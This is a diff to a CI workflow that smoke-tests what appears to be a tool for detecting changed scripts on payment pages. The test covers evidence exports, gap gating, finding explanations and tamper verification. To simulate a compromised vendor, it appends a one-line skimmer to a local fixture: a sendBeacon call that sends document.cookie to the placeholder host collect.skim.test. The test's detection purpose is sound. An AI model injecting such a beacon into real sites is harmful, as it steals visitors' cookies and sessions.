@@ -480,3 +480,76 @@ jobs:
             | jq -e '.detail.loaded_by == ["http://127.0.0.1:8001/widgets/v1/loader.js"]
                      and .detail.rendered_pages == ["http://127.0.0.1:8000/support.html"]
                      and .detail.hosts_added == ["collect.skim.test"]'
+
+      - name: Smoke test evidence exports and explanations
+        env:
+          SENTINEL_DATABASE_URL: ${{ env.SENTINEL_TEST_DATABASE_URL }}
+          SENTINEL_ACTOR: ci
+        run: |
+          python examples/serve.py --port 8000 --cdn-port 8001 &
+          servers=$!
+          trap 'kill "$servers" "${api:-}" 2>/dev/null || true; git checkout -- examples' EXIT
+          for _ in $(seq 1 30); do curl -sf localhost:8001/analytics/v2/tag.js >/dev/null && break; sleep 1; done
+          .venv/bin/sentinel db downgrade base
+          .venv/bin/sentinel db upgrade
+          .venv/bin/sentinel sites add demo --origin http://127.0.0.1:8000 --ignore-robots
+          .venv/bin/sentinel pages add demo http://127.0.0.1:8000/index.html
+          .venv/bin/sentinel pages add demo http://127.0.0.1:8000/checkout.html --payment
+          .venv/bin/sentinel scan run demo > /dev/null || true
+          # Approve the inventory: origin policies for first-party code and the CDN, plus
+          # each inline block by hand.
+          .venv/bin/sentinel policies add demo --origin http://127.0.0.1:8000 --expected-to-change \
+            -j "First-party code, shipped by our own pipeline" > /dev/null
+          .venv/bin/sentinel policies add demo --origin http://127.0.0.1:8001 \
+            -j "Vendors reviewed each quarter" > /dev/null
+          for block in checkout.html#inline-1 checkout.html#inline-2 index.html#inline-1; do
+            .venv/bin/sentinel scripts approve demo "http://127.0.0.1:8000/$block" -j "Reviewed inline code" > /dev/null
+          done
+          .venv/bin/sentinel scan run demo --fail-on-unauthorized > /dev/null
+          ev=$(mktemp -d)
+          # Everything on the checkout is approved and justified; no webhook is configured.
+          .venv/bin/sentinel evidence export demo -o "$ev/clean.json"
+          jq -e '.result == {"pass": 9, "warn": 1, "fail": 0}
+                 and ([.checks[] | select(.status == "warn") | .id] == ["alerts.configured"])
+                 and ([.inventory[] | select(.payment_page)] | length == 6
+                      and all(.status_at_inventory == "approved" and .justification != null))
+                 and (.audit.head_at_end.hash == .audit.chain.head_hash)' "$ev/clean.json"
+          .venv/bin/sentinel evidence export demo --fail-on-gaps > /dev/null
+          # The vendor is compromised: the export now has gaps, and gates on them.
+          echo 'navigator.sendBeacon("https://collect.skim.test/c", document.cookie);' \
+            >> examples/fixture-cdn/analytics/v2/tag.js
+          .venv/bin/sentinel scan run demo > /dev/null || true
+          set +e
+          .venv/bin/sentinel evidence export demo --fail-on-gaps -o "$ev/gaps.json"
+          test $? -eq 7
+          set -e
+          jq -e '[.checks[] | select(.status == "fail") | .id]
+                   == ["inventory.authorized", "findings.handled"]' "$ev/gaps.json"
+          # Explain the finding (built in), and fall back to it when the LLM is unreachable.
+          finding=$(.venv/bin/sentinel findings list demo --json | jq -r '.[0].id')
+          .venv/bin/sentinel findings explain "$finding" --json \
+            | jq -e '.explainer == "builtin" and .cached == false and .advisory
+                     and (.summary | contains("collect.skim.test"))'
+          SENTINEL_EXPLAINER=llm SENTINEL_LLM_BASE_URL=http://127.0.0.1:9/v1 SENTINEL_LLM_MODEL=tiny \
+            .venv/bin/sentinel findings explain "$finding" --json \
+            | jq -e '.explainer == "builtin" and (.fallback | startswith("the model endpoint failed"))'
+          .venv/bin/sentinel evidence export demo -o "$ev/explained.json"
+          jq -e '.findings.findings[0].explanations[0].explainer == "builtin"' "$ev/explained.json"
+          # Exports verify against the file and the database; an edited copy doesn't.
+          .venv/bin/sentinel evidence verify "$ev/explained.json" --against-db
+          .venv/bin/sentinel evidence verify "$ev/clean.json" --against-db
+          jq '.checks[3].status = "pass"' "$ev/gaps.json" > "$ev/edited.json"
+          set +e
+          .venv/bin/sentinel evidence verify "$ev/edited.json"
+          test $? -eq 1
+          set -e
+          .venv/bin/sentinel evidence render "$ev/gaps.json" | grep -q '^| \*\*FAIL\*\* | 11.6.1 | Detected changes were responded to |'
+          # The same over HTTP.
+          .venv/bin/sentinel serve --port 8080 &
+          api=$!
+          for _ in $(seq 1 30); do curl -sf localhost:8080/readyz && break; sleep 1; done
+          curl -sf 'localhost:8080/v1/sites/demo/evidence?days=7' | jq -e '.result.fail == 2'
+          curl -sf -D - -o /dev/null 'localhost:8080/v1/sites/demo/evidence?format=markdown' \
+            | grep -qi '^content-type: text/markdown'
+          curl -sf -X POST "localhost:8080/v1/findings/$finding/explain" \
+            | jq -e '.cached == true and .explainer == "builtin"'
